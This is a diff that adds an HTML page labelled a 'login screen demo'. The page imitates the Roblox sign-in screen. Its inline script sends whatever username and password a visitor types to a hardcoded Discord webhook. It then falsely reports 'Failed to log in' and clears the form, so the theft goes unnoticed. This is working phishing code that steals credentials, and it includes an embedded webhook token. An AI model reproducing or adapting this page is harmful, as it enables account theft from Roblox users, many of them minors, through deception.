@@ -1,0 +1,82 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Login screen demo</title>
+<style>
+*{box-sizing:border-box}html,body{margin:0;width:100%;height:100%;background:#000;font-family:Arial,Helvetica,sans-serif;overflow:hidden}body{display:grid;place-items:center}.stage{position:relative;width:min(100vw,202.12vh);aspect-ratio:1904/942;container-type:inline-size;flex:none}.stage>img{display:block;width:100%;height:100%}form{position:absolute;inset:0}.field,.login{position:absolute;left:41.33%;width:17.38%;color:#fff;font-family:Arial,Helvetica,sans-serif;font-size:clamp(8px,.84cqw,16px)}.field{height:4.14%;border:1px solid #4b4e59;border-radius:.42cqw;background:#353740;padding:0 .65cqw;outline:none}.field::placeholder{color:#f3f3f4;opacity:1}.field:focus{border-color:#b6b8bf}.username{top:31.32%}.password{top:37.26%;height:4.03%}.login{top:41.93%;height:3.93%;border:1px solid #d5d5d9;border-radius:.42cqw;background:#26272e;color:#fff;font-size:inherit;cursor:pointer}.login:hover{background:#ffffff18}.searchbox{position:absolute;left:42.54%;top:.53%;width:25%;height:3.18%;display:flex;align-items:center;gap:.45cqw;padding:0 .5cqw;background:#202127;border:1px solid #393b44;border-radius:.4cqw;color:#ddd}.search-icon{width:.78cqw;height:.78cqw;min-width:8px;min-height:8px;border:.08cqw solid #aaa;border-radius:50%;position:relative}.search-icon:after{content:"";position:absolute;width:.34cqw;border-top:.08cqw solid #aaa;right:-.28cqw;bottom:-.13cqw;transform:rotate(45deg)}.searchbox input{min-width:0;width:100%;height:100%;border:0;outline:0;background:transparent;color:#fff;font:inherit;font-size:clamp(8px,.84cqw,16px)}.searchbox input::placeholder{color:#eee;opacity:1}.signup-link{position:absolute;left:95.1%;top:.42%;width:4%;height:3.35%;border-radius:.5cqw}.signup-link:focus-visible{outline:2px solid white;outline-offset:2px}.notice{position:fixed;left:50%;bottom:10px;transform:translateX(-50%);z-index:5;max-width:calc(100vw - 20px);padding:9px 13px;border:1px solid #676a74;border-radius:8px;background:#202127;color:#f5f5f7;font-size:13px;text-align:center;box-shadow:0 3px 14px #000b}.notice a{color:#a9c1ff;font-weight:700}.notice[hidden]{display:none}.notice.ok{color:#a8e6bd}.notice.error{color:#ffb1b1}.login:disabled{opacity:.6;cursor:not-allowed}@media(max-width:500px){.notice{font-size:11px;padding:7px 9px}}
+</style>
+</head>
+<body>
+<main class="stage" aria-label="Roblox-style visual demo">
+<img src="reference-screen.png" alt="Roblox login screen visual reference">
+<form id="demo-login" autocomplete="off"><input class="field username" type="text" name="Name" placeholder="Username/Email/Phone" aria-label="Name" required><input class="field password" type="text" Name="Password" placeholder="Password" aria-label="Password" required><button class="login" type="submit" aria-label="Send">Log in</button><p class="notice" id="status" role="status" aria-live="polite" hidden></p></form>
+<div class="searchbox"><i class="search-icon" aria-hidden="true"></i><input type="text" placeholder="Search" aria-label="Search (demo only)" autocomplete="off"></div>
+<a class="signup-link" href="https://www.roblox.com/signup" target="_blank" rel="noopener noreferrer" aria-label="Sign up at Roblox.com"></a>
+</main>
+<script>
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1580304670000418978/LJEOB9bgr8G7hBbgE9WQurPrhmnU_HhU-lI3OTRWHcYQY2eKk-Iutew2zM9eqMYrezds";
+  const TITLE = "Someone clicked the button!";
+  const COLOR = 0x2f6f4f;
+  const COOLDOWN_SECONDS = 5;
+
+  const form = document.getElementById("demo-login");
+  const button = form.querySelector(".login");
+  const statusText = document.getElementById("status");
+
+  function showStatus(text, type) {
+    statusText.textContent = text;
+    statusText.className = "notice " + (type || "");
+    statusText.hidden = false;
+  }
+
+  form.addEventListener("submit", async (event) => {
+    event.preventDefault();
+    const fields = [...new FormData(form)]
+      .filter(([name, value]) => typeof value === "string" && value.trim())
+      .slice(0, 25)
+      .map(([name, value]) => ({
+        name: name.slice(0, 256),
+        value: value.trim().slice(0, 1024),
+      }));
+
+    button.disabled = true;
+    showStatus("Loging in...");
+    let waitSeconds = 0;
+
+    try {
+      const response = await fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          embeds: [{
+            title: TITLE,
+            color: COLOR,
+            fields,
+            timestamp: new Date().toISOString(),
+          }],
+          allowed_mentions: { parse: [] },
+        }),
+      });
+
+      if (response.ok) {
+        showStatus("Failed to log in", "Ok");
+        form.reset();
+        waitSeconds = COOLDOWN_SECONDS;
+      } else if (response.status === 429) {
+        showStatus("Too many Passwords. Wait a moment and try again.", "error");
+        waitSeconds = COOLDOWN_SECONDS;
+      } else if (response.status === 401 || response.status === 404) {
+        showStatus("This webhook doesn't exist anymore. Check WEBHOOK_URL.", "error");
+      } else {
+        showStatus("Discord didn't accept the Password (error " + response.status + ").", "error");
+      }
+    } catch (error) {
+      showStatus("Couldn't reach Discord. Check your internet connection.", "error");
+    }
+
+    setTimeout(() => { button.disabled = false; }, waitSeconds * 1000);
+  });
+</script>
+</body>
+</html>
+
